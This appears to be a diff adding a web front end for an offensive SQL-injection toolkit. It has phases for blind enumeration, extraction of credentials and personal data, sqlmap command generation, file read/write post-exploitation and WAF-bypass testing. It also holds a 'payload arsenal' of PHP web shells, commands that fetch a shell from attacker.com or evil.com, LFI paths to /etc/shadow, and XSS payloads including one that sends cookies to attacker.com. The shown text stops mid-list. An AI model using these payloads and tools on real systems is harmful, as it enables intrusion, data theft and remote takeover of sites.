+          <input id="p4delay" type="number" value="3" min="1" max="10" style="max-width:65px;" />
+          <input id="p4maxtables" type="number" value="10" min="1" max="50" style="max-width:65px;" placeholder="Max tables" />
+          <button class="expl-btn" style="background:#16a34a;" onclick="runPhase4()"><i class="fa-solid fa-play"></i> Enum Tables</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p4prog"></div></div>
+        <div class="expl-terminal" id="p4out">⟳ Ready.</div>
+        <div id="p4result"></div>
+      </div>
+    </div>
+
+    <!-- PHASE 5: Column Enumeration -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p5')">
+        <span class="exploit-phase-badge" style="background:rgba(2,132,199,0.2);color:#38bdf8;">PHASE 5</span>
+        <span class="exploit-title"><i class="fa-solid fa-list-columns"></i> Column Enumeration per Table</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p5"></i>
+      </div>
+      <div class="exploit-body" id="p5">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Extracts column names from a specific table using information_schema via time-based blind injection.</p>
+        <div class="expl-input-row">
+          <input id="p5url" placeholder="http://target.com/page?id=1" />
+          <input id="p5param" placeholder="param" style="max-width:120px;" />
+          <input id="p5table" placeholder="table name (e.g. users)" style="max-width:160px;" />
+          <input id="p5delay" type="number" value="3" min="1" max="10" style="max-width:65px;" />
+          <button class="expl-btn" style="background:#0284c7;" onclick="runPhase5()"><i class="fa-solid fa-play"></i> Enum Columns</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p5prog"></div></div>
+        <div class="expl-terminal" id="p5out">⟳ Ready.</div>
+        <div id="p5result"></div>
+      </div>
+    </div>
+
+    <!-- PHASE 6: Data Extraction -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p6')">
+        <span class="exploit-phase-badge" style="background:rgba(124,58,237,0.2);color:#a78bfa;">PHASE 6</span>
+        <span class="exploit-title"><i class="fa-solid fa-key"></i> Data Extraction (Credentials / PII)</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p6"></i>
+      </div>
+      <div class="exploit-body" id="p6">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Extracts row data from target table/column(s) via blind time-based injection.</p>
+        <div class="expl-input-row">
+          <input id="p6url" placeholder="http://target.com/page?id=1" />
+          <input id="p6param" placeholder="param" style="max-width:120px;" />
+          <input id="p6table" placeholder="table" style="max-width:130px;" />
+          <input id="p6cols" placeholder="col1,col2 (concat)" style="max-width:160px;" />
+          <input id="p6delay" type="number" value="3" min="1" max="10" style="max-width:65px;" />
+          <input id="p6maxrows" type="number" value="5" min="1" max="50" style="max-width:65px;" placeholder="Rows" />
+          <button class="expl-btn" style="background:#7c3aed;" onclick="runPhase6()"><i class="fa-solid fa-play"></i> Extract Data</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p6prog"></div></div>
+        <div class="expl-terminal" id="p6out">⟳ Ready.</div>
+        <div id="p6result"></div>
+      </div>
+    </div>
+
+    <!-- PHASE 7: sqlmap Automation -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p7')">
+        <span class="exploit-phase-badge" style="background:rgba(219,39,119,0.2);color:#f472b6;">PHASE 7</span>
+        <span class="exploit-title"><i class="fa-solid fa-robot"></i> sqlmap Automation Commands Generator</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p7"></i>
+      </div>
+      <div class="exploit-body" id="p7">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Generates ready-to-run sqlmap commands for escalation. Run from your terminal.</p>
+        <div class="expl-input-row">
+          <input id="p7url" placeholder="http://target.com/page?id=1" />
+          <select id="p7tech" style="max-width:160px;">
+            <option value="T">Time-based (T)</option>
+            <option value="E">Error-based (E)</option>
+            <option value="U">UNION (U)</option>
+            <option value="B">Boolean (B)</option>
+            <option value="BEUT">All (BEUT)</option>
+          </select>
+          <input id="p7db" placeholder="dbname (optional)" style="max-width:140px;" />
+          <input id="p7table" placeholder="table (optional)" style="max-width:130px;" />
+          <button class="expl-btn" style="background:#db2777;" onclick="generateSqlmap()"><i class="fa-solid fa-code"></i> Generate Commands</button>
+        </div>
+        <div class="expl-terminal" id="p7out" style="min-height:120px;">⟳ Fill in target URL and click Generate Commands.</div>
+        <button class="expl-btn" style="background:rgba(255,255,255,0.07);margin-top:6px;" onclick="copySqlmap()"><i class="fa-solid fa-copy"></i> Copy All Commands</button>
+      </div>
+    </div>
+
+    <!-- PHASE 8: Post-Exploitation -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p8')">
+        <span class="exploit-phase-badge" style="background:rgba(220,38,38,0.3);color:#fca5a5;">PHASE 8</span>
+        <span class="exploit-title"><i class="fa-solid fa-terminal"></i> Post-Exploitation Payloads (File R/W)</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p8"></i>
+      </div>
+      <div class="exploit-body" id="p8">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">LOAD_FILE read and OUTFILE write payloads. Load into the Custom Payload Editor above.</p>
+        <div class="expl-input-row">
+          <input id="p8file" placeholder="/etc/passwd" style="flex:1;" />
+          <input id="p8param" placeholder="param" style="max-width:120px;" />
+          <button class="expl-btn" style="background:#ef4444;" onclick="genPhase8()"><i class="fa-solid fa-fire"></i> Generate Payloads</button>
+        </div>
+        <div id="p8chips" class="expl-grid" style="margin-top:10px;"></div>
+        <div style="margin-top:10px;padding:10px;background:rgba(239,68,68,0.07);border:1px solid rgba(239,68,68,0.2);border-radius:5px;font-size:0.75rem;color:#fca5a5;">
+          <i class="fa-solid fa-triangle-exclamation"></i> These payloads require FILE privilege in MySQL. Requires <code>secure_file_priv</code> to be disabled.
+        </div>
+      </div>
+    </div>
+
+    <!-- PHASE 9: Additional Discovery -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p9')">
+        <span class="exploit-phase-badge" style="background:rgba(8,145,178,0.2);color:#67e8f9;">PHASE 9</span>
+        <span class="exploit-title"><i class="fa-solid fa-binoculars"></i> Additional Vulnerability Discovery (Path / Header / XSS)</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p9"></i>
+      </div>
+      <div class="exploit-body" id="p9">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Directory enumeration, host header injection, LFI probes, and common sensitive path checks.</p>
+        <div class="expl-input-row">
+          <input id="p9url" placeholder="http://target.com/" />
+          <button class="expl-btn" style="background:#0891b2;" onclick="runPhase9()"><i class="fa-solid fa-play"></i> Run Discovery</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p9prog"></div></div>
+        <div class="expl-terminal" id="p9out">⟳ Ready.</div>
+        <div id="p9result" style="margin-top:10px;"></div>
+      </div>
+    </div>
+
+  </div>
+</div>
+{% endblock %}
+
+{% block extra_scripts %}
+<script>
+    // ── State Persistence: restore form on page load ──
+    window.addEventListener('contentUpdated', function () {
+        if (typeof CyberState !== 'undefined') CyberState.autoHook();
+    });
+
+    // ── HackBar Logic ──
+    function insertPayload() {
+        var lib = document.getElementById('payloadLib');
+        var input = document.getElementById('customPayload');
+        input.value = lib.value;
+    }
+
+    function _log(msg, color = "#a1a1aa") {
+        var hc = document.getElementById('hackbarConsole');
+        var hl = document.getElementById('hackbarLogs');
+        hc.style.display = 'block';
+        var d = document.createElement('div');
+        d.innerHTML = `<span style="color:${color}">${msg}</span>`;
+        hl.appendChild(d);
+        hc.scrollTop = hc.scrollHeight;
+    }
+
+    function _clearLogs() {
+        document.getElementById('hackbarLogs').innerHTML = "";
+        document.getElementById('hackbarConsole').style.display = 'block';
+    }
+
+    function getReqData() {
+        var u = document.getElementById('targetUrl').value;
+        var p = document.getElementById('targetParam').value;
+        var m = document.getElementById('httpMethod').value;
+        var extraHeaders = {};
+        try {
+            var th = document.getElementById('tamperHeaders');
+            if (th && th.value.trim()) extraHeaders = JSON.parse(th.value.trim());
+        } catch (e) { }
+        var postBody = "";
+        var pb = document.getElementById('postBodyData');
+        if (pb && pb.value.trim()) postBody = pb.value.trim();
+        return { url: u, param: p, method: m, headers: extraHeaders, post_body: postBody };
+    }
+
+    function synthesizePayload() {
+        var db = document.getElementById('synthDb').value;
+        var goal = document.getElementById('synthGoal').value;
+        var obf = document.getElementById('synthObf').value;
+        var p = "";
+
+        var authPayloads = { mysql: "' OR '1'='1'-- -", mssql: "' OR 1=1--", postgres: "' OR '1'='1'--", oracle: "' OR '1'='1'--" };
+        var unionPayloads = { mysql: "' UNION SELECT NULL,version(),user()-- -", mssql: "' UNION SELECT NULL,@@version,NULL--", postgres: "' UNION SELECT NULL,version(),current_user--", oracle: "' UNION SELECT NULL,banner,NULL FROM v$version--" };
+        var errorPayloads = { mysql: "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -", mssql: "' AND 1=CONVERT(int,@@version)--", postgres: "' AND 1=CAST(version() AS int)--", oracle: "' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE ROWNUM=1))--" };
+        var timePayloads = { mysql: "' AND SLEEP(5)-- -", mssql: "'; WAITFOR DELAY '0:0:5'--", postgres: "'; SELECT pg_sleep(5)--", oracle: "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)--" };
+
+        if (goal === "auth") p = authPayloads[db] || authPayloads.mysql;
+        if (goal === "union") p = unionPayloads[db] || unionPayloads.mysql;
+        if (goal === "error") p = errorPayloads[db] || errorPayloads.mysql;
+        if (goal === "time") p = timePayloads[db] || timePayloads.mysql;
+
+        if (obf === "url") p = encodeURIComponent(p);
+        else if (obf === "hex") p = p.split('').map(function (c) { return '%' + c.charCodeAt(0).toString(16); }).join('');
+        else if (obf === "comments") p = p.replace(/ /g, "/**/");
+        else if (obf === "spaces") p = p.replace(/ /g, "%09");
+
+        document.getElementById('customPayload').value = p;
+        _log("[+] Synthesized [" + db.toUpperCase() + "/" + goal + "/" + obf + "]: " + p, "var(--neon-blue)");
+    }
+
+    async function runRogueCrawler() {
+        var u = document.getElementById('targetUrl').value.trim();
+        if (!u) { _clearLogs(); return _log("[!] Target URL required.", "var(--neon-danger)"); }
+        try { new URL(u); } catch (_) { _clearLogs(); return _log("[!] Invalid URL format. Include http:// or https://", "var(--neon-danger)"); }
+        _clearLogs();
+        _log("[*] Initializing Rogue Crawler — scanning forms and params...");
+        try {
+            var res = await fetch("/api/sql/rogue_crawl", {
+                method: "POST", headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ url: u })
+            });
+            if (!res.ok) { _log("[!] Server error " + res.status, "var(--neon-danger)"); return; }
+            var data = await res.json();
+            if (data.error) { _log("[!] Error: " + data.error, "var(--neon-danger)"); return; }
+            var injUrls = data.injectable_urls || [];
+            _log("[+] Crawl done — " + data.params.length + " param(s) found | " + injUrls.length + " injectable endpoint(s)", "var(--neon-success)");
+            if (data.params.length === 0 && injUrls.length === 0) {
+                _log("[–] No params or forms found. Try appending ?id=1 to your URL, or switch to POST.", "#fbbf24");
+            } else {
+                // Show injectable URLs (form actions + parameterised links)
+                if (injUrls.length > 0) {
+                    _log("─────────────────────────────────────────────────────", "#374151");
+                    _log("[i] Injectable endpoints found — click to load into scanner:", "#94a3b8");
+                    injUrls.slice(0,12).forEach(function(iu) {
+                        var d2 = document.createElement('div');
+                        d2.style.cssText = "padding:3px 0;";
+                        var link = document.createElement('a');
+                        link.href = "#";
+                        link.style.cssText = "color:var(--neon-blue); text-decoration:underline; cursor:pointer; font-size:0.82rem;";
+                        var paramList = iu.params.join(", ");
+                        link.textContent = "  → [" + (iu.method||"GET") + "] " + iu.url + "  ⬡ params: " + paramList;
+                        link.onclick = function(e) {
+                            e.preventDefault();
+                            document.getElementById("targetUrl").value = iu.url;
+                            document.getElementById("targetParam").value = iu.params[0];
+                            if (iu.method && iu.method.toUpperCase() === "POST") {
+                                document.getElementById("httpMethod").value = "POST";
+                            }
+                            autoDetectParams(iu.url);
+                            _log("[✓] Loaded: " + iu.url + " | param: " + iu.params[0], "var(--neon-success)");
+                        };
+                        d2.appendChild(link);
+                        document.getElementById("hackbarLogs").appendChild(d2);
+                        document.getElementById("hackbarConsole").scrollTop = 9999;
+                    });
+                    // Auto-load first target
+                    var first = injUrls[0];
+                    document.getElementById("targetUrl").value = first.url;
+                    document.getElementById("targetParam").value = first.params[0];
+                    if (first.method && first.method.toUpperCase() === "POST") {
+                        document.getElementById("httpMethod").value = "POST";
+                    }
+                    autoDetectParams(first.url);
+                    _log("[✓] Auto-loaded first endpoint into scanner. Hit Full Auto Scan to start.", "var(--neon-success)");
+                }
+                if (data.params.length > 0) {
+                    _log("─────────────────────────────────────────────────────", "#374151");
+                    _log("[i] All discovered param names (click to lock):", "#94a3b8");
+                }
+            }
+            data.params.forEach(function (p) {
+                var d2 = document.createElement('div');
+                d2.style.cssText = "color:#a1a1aa; padding:2px 0;";
+                var link = document.createElement('a');
+                link.href = "#";
+                link.style.cssText = "color:var(--neon-blue); text-decoration:underline; cursor:pointer;";
+                link.textContent = "  → " + p;
+                link.onclick = function (e) {
+                    e.preventDefault();
+                    document.getElementById('targetParam').value = p;
+                    _log("[✓] Param locked: " + p, "var(--c-green)");
+                };
+                d2.appendChild(link);
+                document.getElementById('hackbarLogs').appendChild(d2);
+                document.getElementById('hackbarConsole').scrollTop = 9999;
+            });
+        } catch (e) { _log("[!] Request failed: " + e.message, "var(--neon-danger)"); }
+    }
+
+    async function runMatrixDiff() {
+        var d = getReqData();
+        d.payload = document.getElementById('customPayload').value;
+        if (!d.url) return alert("Target URL required!");
+        if (!d.payload) return alert("Enter a payload in the Custom Payload Editor first!");
+        _clearLogs();
+        _log("[*] Matrix Diff: Firing TRUE vs FALSE payloads...");
+        try {
+            var res = await fetch("/api/sql/diff_test", {
+                method: "POST", headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(d)
+            });
+            var data = await res.json();
+            if (data.error) return _log("[!] Error: " + data.error, "var(--neon-danger)");
+            var diff = Math.abs(data.true_len - data.false_len);
+            _log("[+] TRUE  payload : " + data.true_payload);
+            _log("[+] FALSE payload : " + data.false_payload);
+            _log("[+] TRUE  response: " + data.true_len + " bytes");
+            _log("[+] FALSE response: " + data.false_len + " bytes");
+            _log("[!] Delta: " + diff + " bytes", diff > 20 ? "var(--neon-danger)" : "var(--neon-warning)");
+            if (diff > 20) _log("[✓] BLIND SQL INJECTION CONFIRMED — significant response difference!", "var(--neon-success)");
+            else _log("[-] No significant difference detected. Try another payload.");
+        } catch (e) { _log("[!] Request failed: " + e, "var(--neon-danger)"); }
+    }
+
+    async function runAutoColumn() {
+        var d = getReqData();
+        if (!d.url) return alert("Target URL required!");
+        _clearLogs();
+        _log("[*] Initializing automated column finder...");
+        _log("[*] Sending ORDER BY probes (1-20)...");
+
+        try {
+            var res = await fetch("/api/sql/find_columns", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(d)
+            });
+            var data = await res.json();
+            if (data.error) return _log(`[!] Error: ${data.error}`, "var(--neon-danger)");
+
+            _log(`[+] ORDER BY probing completed.`);
+            data.order_by_probe.forEach(p => {
+                if (p.error) _log(`    ${p.payload} -> ERROR (Boundary crossed)`, "var(--neon-danger)");
+            });
+
+            if (data.found_columns) {
+                _log(`[+] Success! Database has ${data.found_columns} columns.`, "var(--neon-success)");
+                _log(`[+] Generating UNION payload: ${data.extraction_payload}`, "var(--neon-blue)");
+                document.getElementById('customPayload').value = data.extraction_payload;
+            } else {
+                _log("[-] Could not determine column count automatically.", "var(--neon-warning)");
+            }
+
+        } catch (e) {
+            _log(`[!] Request failed: ${e}`, "var(--neon-danger)");
+        }
+    }
+
+    async function runWafTest() {
+        var d = getReqData();
+        d.intensity = parseInt(document.getElementById('wafIntensity').value || 5);
+        if (!d.url) { _clearLogs(); return _log("[!] Target URL required.", "var(--neon-danger)"); }
+        if (!d.param) { _clearLogs(); return _log("[!] Target Parameter required.", "var(--neon-danger)"); }
+        try { new URL(d.url); } catch (_) { _clearLogs(); return _log("[!] Invalid URL format.", "var(--neon-danger)"); }
+        _clearLogs();
+        _log("[*] WAF Bypass Tester — Intensity: " + d.intensity + " | Target: " + d.url);
+        _log("[*] Firing payload mutations...");
+        try {
+            var res = await fetch("/api/sql/waf_test", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(d)
+            });
+            if (!res.ok) { _log("[!] Server error " + res.status, "var(--neon-danger)"); return; }
+            var data = await res.json();
+            if (data.error) { _log("[!] Error: " + data.error, "var(--neon-danger)"); return; }
+
+            _log("[i] Baseline HTTP " + data.baseline_status + " | Testing " + data.total + " payload variants...", "#94a3b8");
+            _log("─────────────────────────────────────────");
+            data.results.forEach(function (r) {
+                if (r.verdict === "PASSED") {
+                    _log("[✓] PASSED  : " + r.name + " → HTTP " + r.status, "var(--c-green)");
+                } else if (r.verdict === "ERROR_LEAK") {
+                    _log("[!] SQL LEAK: " + r.name + " → WAF missed SQL error!", "var(--neon-blue)");
+                } else if (r.verdict === "ERROR") {
+                    _log("[?] ERROR   : " + r.name + " → " + (r.msg || "connection failed"), "#64748b");
+                } else {
+                    _log("[✗] BLOCKED : " + r.name + " → HTTP " + r.status, "#ef4444");
+                }
+            });
+            _log("─────────────────────────────────────────");
+            var bypassColor = data.passed_count > 0 ? "var(--neon-danger)" : "var(--c-green)";
+            _log("[*] Result: " + data.passed_count + "/" + data.total + " payloads bypassed the WAF.", bypassColor);
+            if (data.passed_count === 0) _log("[✓] WAF appears to be blocking all tested payloads.", "var(--c-green)");
+        } catch (e) {
+            _log("[!] Request failed: " + e.message, "var(--neon-danger)");
+        }
+    }
+
+    async function executeSinglePayload() {
+        var d = getReqData();
+        d.payload = document.getElementById('customPayload').value.trim();
+        if (!d.url) { _clearLogs(); return _log("[!] Target URL is required.", "var(--neon-danger)"); }
+        if (!d.param) { _clearLogs(); return _log("[!] Target Parameter is required — fill the 'Target Param' field.", "var(--neon-danger)"); }
+        if (!d.payload) { _clearLogs(); return _log("[!] Enter a payload first.", "var(--neon-danger)"); }
+
+        // Validate URL
+        try { new URL(d.url); } catch (_) {
+            _clearLogs();
+            return _log("[!] Invalid URL format. Include http:// or https://", "var(--neon-danger)");
+        }
+
+        var safe = document.getElementById('safeModeToggle').checked;
+        if (safe) {
+            var pUp = d.payload.toUpperCase();
+            if (pUp.includes("DROP") || pUp.includes("DELETE") || pUp.includes("UPDATE") || pUp.includes("INSERT INTO")) {
+                _clearLogs();
+                return _log("[!] SAFE MODE BLOCKED: Destructive payload detected! Disable Safe Mode to proceed.", "var(--neon-danger)");
+            }
+        }
+
+        _clearLogs();
+        if (!_hbHistory.length || _hbHistory[_hbHistory.length - 1] !== d.payload) {
+            _hbHistory.push(d.payload);
+            _hbHistIdx = _hbHistory.length - 1;
+        }
+
+        // Spinner while waiting
+        var spinnerEl = document.createElement('div');
+        spinnerEl.id = 'hbSpinner';
+        spinnerEl.innerHTML = "<span style='color:var(--neon-blue)'>[*] Firing payload against <b>" +
+            d.url.replace(/</g, '&lt;') + "</b> param=<b>" + d.param + "</b> method=" + d.method + "</span>";
+        document.getElementById('hackbarLogs').appendChild(spinnerEl);
+        document.getElementById('hackbarConsole').style.display = 'block';
+
+        var dotEl = document.createElement('div');
+        dotEl.id = 'hbDots';
+        dotEl.innerHTML = "<span style='color:#555'>[...] Waiting for response</span>";
+        document.getElementById('hackbarLogs').appendChild(dotEl);
+        var dotTimer = setInterval(function () {
+            var s = dotEl.querySelector('span');
+            if (s) s.textContent = s.textContent.length > 50 ? '[...] Waiting for response.' : s.textContent + '.';
+        }, 500);
+
+        try {
+            var res = await fetch("/api/sql/exec_payload", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(d)
+            });
+            clearInterval(dotTimer);
+            var dotElRef = document.getElementById('hbDots');
+            if (dotElRef) dotElRef.remove();
+
+            if (!res.ok) {
+                var errJson = {};
+                try { errJson = await res.json(); } catch (_) { }
+                _log("[!] Server error " + res.status + ": " + (errJson.error || res.statusText), "var(--neon-danger)");
+                return;
+            }
+            var data = await res.json();
+            if (data.error) { _log("[!] Error: " + data.error, "var(--neon-danger)"); return; }
+
+            // ── Result summary ──
+            var timeColor = data.response_time >= 3.5 ? "var(--neon-danger)" : data.response_time >= 1.5 ? "var(--c-yellow)" : "var(--neon-success)";
+            _log("─────────────────────────────────────────");
+            _log("[+] HTTP Status   : " + data.status_code + (data.status_code >= 500 ? " ⚠ Server Error" : data.status_code === 403 ? " ⚠ Blocked" : ""));
+            _log("[+] Response Time : " + data.response_time + "s", timeColor);
+            _log("[+] Response Size : " + (data.response_size || 0).toLocaleString() + " bytes");
+
+            // ── Detection verdict ──
+            if (data.detected_db) {
+                _log("", "");
+                _log("╔═══════════════════════════════════════╗", "var(--neon-danger)");
+                _log("║  ⚠  SQL ERROR LEAK DETECTED           ║", "var(--neon-danger)");
+                _log("║  Database: " + data.detected_db.padEnd(28) + "║", "var(--neon-danger)");
+                _log("╚═══════════════════════════════════════╝", "var(--neon-danger)");
+                if (data.matched_errors && data.matched_errors.length)
+                    _log("  Matched signatures: " + data.matched_errors.slice(0, 3).join(' | '), "var(--neon-danger)");
+            } else if (data.time_based_blind || data.response_time >= 3.5) {
+                _log("", "");
+                _log("╔═══════════════════════════════════════╗", "var(--neon-danger)");
+                _log("║  ⏱  TIME-BASED BLIND SQLi DETECTED    ║", "var(--neon-danger)");
+                _log("║  Delay: " + String(data.response_time + "s").padEnd(31) + "║", "var(--neon-danger)");
+                _log("╚═══════════════════════════════════════╝", "var(--neon-danger)");
+            } else {
+                _log("[–] No SQL errors detected in response.", "#4ade80");
+                _log("[i] Try: error-based → boolean → time-based payloads.", "#64748b");
+            }
+
+            if (data.snippet) {
+                _log("");
+                _log("[i] Error context snippet:", "#94a3b8");
+                var pre = document.createElement('pre');
+                pre.style.cssText = "background:#0a0a0f;border:1px solid #374151;padding:8px;margin:4px 0;font-size:0.78rem;color:#fbbf24;border-radius:4px;overflow-x:auto;white-space:pre-wrap;word-break:break-all;";
+                pre.textContent = data.snippet;
+                document.getElementById('hackbarLogs').appendChild(pre);
+            }
+
+            if (data.html) {
+                document.getElementById('liveBrowserContainer').style.display = 'block';
+                try {
+                    var baseUrl = new URL(d.url).origin;
+                    var finalHtml = data.html;
+                    var headMatch = finalHtml.match(/<head[^>]*>/i);
+                    if (headMatch) {
+                        finalHtml = finalHtml.replace(headMatch[0], headMatch[0] + '<base href="' + baseUrl + '/">');
+                    } else {
+                        finalHtml = '<base href="' + baseUrl + '/">' + finalHtml;
+                    }
+                    document.getElementById('liveBrowserIframe').srcdoc = finalHtml;
+                } catch (urlErr) {
+                    document.getElementById('liveBrowserIframe').srcdoc = data.html;
+                }
+            }
+
+        } catch (e) {
+            clearInterval(dotTimer);
+            var de = document.getElementById('hbDots');
+            if (de) de.remove();
+            _log("[!] Request failed: " + e.message, "var(--neon-danger)");
+            _log("[i] Check that the target URL is reachable and that you're logged in.", "#64748b");
+        }
+    }
+
+    // ═══ CLASSIFIED PAYLOAD ARSENAL ═══
+    var PAYLOAD_CATS = {
+        rce: {
+            label: "RCE — Remote Code Execution",
+            payloads: [
+                "ls", "id", "uname -a", "whoami", "which python", "which python3",
+                "cat /etc/passwd", "cat /etc/shadow", "cat /etc/hosts",
+                "phpinfo()", "<?php phpinfo(); ?>",
+                "<?php passthru('whoami'); ?>",
+                "<?php system('id'); ?>",
+                "<?php system('ls'); ?>",
+                "<?php exec('id',$out); echo implode(\"\\n\",$out); ?>",
+                "<?php echo shell_exec($_GET['cmd']); ?>",
+                "<?php echo system($_GET['cmd']); ?>",
+                "<?php passthru($_GET['cmd']); ?>",
+                "<?php $cmd=$_GET['cmd']; echo `$cmd`; ?>",
+                "'; ls --",
+                "'; id --",
+                "'; cat /etc/passwd --",
+                "1; wget http://attacker.com/shell.php -O /tmp/shell.php",
+                "| id", "| whoami", "| ls -la",
+                "CMD [GET]  — ?cmd=id",
+                "CMD [POST] — cmd=id",
+                "CMD -> ?%a0=id",
+                "CMD -> ?ctime=exec&atime=id",
+                "RFI [GET]  — ?file=http://evil.com/shell.txt",
+                "RFI [POST] — file=http://evil.com/shell.txt",
+                "php create file — <?php file_put_contents('shell.php','<?php system($_GET[\"c\"]);?>'); ?>",
+                "Upload shell disabled exec,shell_exec,system,passthru — use proc_open",
+                "<?php $d=base64_decode('c3lzdGVt');$d($_GET['c']); ?>"
+            ]
+        },
+        lfi: {
+            label: "LFI — Local File Inclusion",
+            payloads: [
+                "../etc/passwd", "../../etc/passwd", "../../../etc/passwd",
+                "../../../../etc/passwd", "../../../../../etc/passwd",
+                "../../../../../../etc/passwd",
+                "....//....//....//etc/passwd",
+                "..%2F..%2Fetc%2Fpasswd",
+                "%2e%2e%2fetc%2fpasswd",
+                "%252e%252e%252fetc%252fpasswd",
+                "/etc/passwd", "C:\\Windows\\win.ini", "C:\\boot.ini",
+                "C:\\Windows\\System32\\drivers\\etc\\hosts",
+                "php://filter/convert.base64-encode/resource=index.php",
+                "php://filter/read=string.rot13/resource=index.php",
+                "php://input", "php://stdin",
+                "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=",
+                "expect://id", "/proc/self/environ", "/proc/self/cmdline",
+                "/var/log/apache2/access.log", "/var/log/nginx/access.log",
+                "/var/mail/www-data", "/tmp/sess_SESSIONID",
+                "phar://shell.phar/test", "zip://shell.zip#shell.php",
+                "../../../var/www/html/config.php",
+                "..%252f..%252f..%252fetc%252fpasswd"
+            ]
+        },
+        xss: {
+            label: "XSS — Cross Site Scripting",
+            payloads: [
+                "<script>alert(1);<\/script>", "<script>alert('XSS');<\/script>",
+                "<IMG SRC=javascript:alert(&quot;XSS&quot;)>", "<IMG SRC=javascript:alert('XSS')>",
+                "<scr<script>ipt>alert('XSS');</scr<\/script>ipt>",
+                "'><script>alert(0)<\/script>", "<img src=foo.png onerror=alert(/xssed/) />",
+                "<style>@im\\port'\\ja\\vasc\\ript:alert(\"XSS\")';<\/style>",
+                "<marquee><script>alert('XSS')<\/script><\/marquee>",
+                "<IMG SRC=\"jav&#x09;ascript:alert('XSS');\">",
+                "<IMG SRC=\"jav&#x0A;ascript:alert('XSS');\">",
+                "<IMG SRC=\"jav&#x0D;ascript:alert('XSS');\">",
+                "<script src=http://yoursite.com/your_files.js><\/script>",
+                "<\/title><script>alert(/xss/)<\/script>",
+                "<\/textarea><script>alert(/xss/)<\/script>",
+                "<IMG LOWSRC=\"javascript:alert('XSS')\">", "<IMG DYNSRC=\"javascript:alert('XSS')\">",
+                "<font style='color:expression(alert(document.cookie))'>",
+                "<img src=javascript:alert('XSS')>",
+                "<script language=JavaScript>alert('XSS')<\/script>",
+                "<svg/onload=alert%26%23x00000000028;%27xss%27%26%23x00000000029;>",
+                "<body onunload=javascript:alert('XSS');>", "<body onLoad='alert(\"XSS\");'>",
+                "[color=red' onmouseover='alert(\"xss\")']mouseover[/color]",
+                "'/></a></><img src=1.gif onerror=alert(1)>", "window.alert('Bonjour !');",
+                "<iframe<?php echo chr(11)?> onload=alert('XSS')><\/iframe>",
+                "'><marquee><h1>XSS</h1><\/marquee>",
+                "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=javascript:alert('XSS');\">",
+                "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;URL=http://;URL=javascript:alert('XSS');\">",
+                "<script>var x = 1; alert(x)<\/script>",
+                "<STYLE type='text/css'>BODY{background:url('javascript:alert(\"XSS\")')}<\/STYLE>",
+                "<?='<SCRIPT>alert('XSS')<\/SCRIPT>'?>", "<IMG SRC='vbscript:msgbox(\"XSS\")'>",
+                "' onfocus=alert(document.domain) '> <",
+                "<FRAMESET><FRAME SRC=\"javascript:alert('XSS');\"><\/FRAMESET>",
+                "<STYLE>li {list-style-image: url(\"javascript:alert('XSS');\");}<\/STYLE><UL><LI>XSS",
+                "<BASE HREF='javascript:alert(\"XSS\");//'>", "<br size=\"{alert('XSS')}\">",
+                "<scrscriptipt>alert(1)</scrscriptipt>", "</br style=a:expression(alert())>",
+                "<\/script><script>alert(1)<\/script>",
+                "'><BODY onload=alert('XSS')>", "Execute(MsgBox(chr(88)&chr(83)&chr(83)))<",
+                "<body onLoad='while(true) alert(\"XSS\");'>",
+                "\"><\/title><script>alert(1111)<\/script>",
+                "</textarea\"><script>alert(document.cookie)<\/script>",
+                "data:text/html;charset=utf-7;base64,Pz48c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+",
+                "<script>alert(1)<\/script>", "\"><script>alert(1)<\/script>", "'><script>alert(1)<\/script>",
+                "<img src=x onerror=alert(1)>", "<svg onload=alert(1)>",
+                "<details open ontoggle=alert(1)>", "<input onfocus=alert(1) autofocus>",
+                "javascript:alert(1)", "'-alert(1)-'", "{{ '{{' }}constructor.constructor('alert(1)'){{ '}}' }}()",
+                "{{ '{{' }}7*7{{ '}}' }}", "${7*7}", "<%= 7*7 %>",
+                "<script>fetch('https://attacker.com/?c='+document.cookie)<\/script>"
+            ]
+        },
+
+        union: {
+            label: "Union Select Bypass",
+            payloads: [
+                "UNunionION+SEselectLECT",
+                "uni%0bon+se%0blect",
+                "union%23foo*%2F*bar%0D%0Aselect%23foo%0D%0A",
+                "REVERSE(noinu)+REVERSE(tceles)",
+                "or .0union/**/distinctrow select/**/distinctrow",
+                "And .0union/**/distinctrow select/**/distinctrow",
+                "And .0UnIOn-- -%0ASeLe%43t",
+                "/*!50000UNION*/",
+                "/*!50000UNION/**_**/",
+                "/*!50000SELECT*/", "/*!50000SELECT/**_**/",
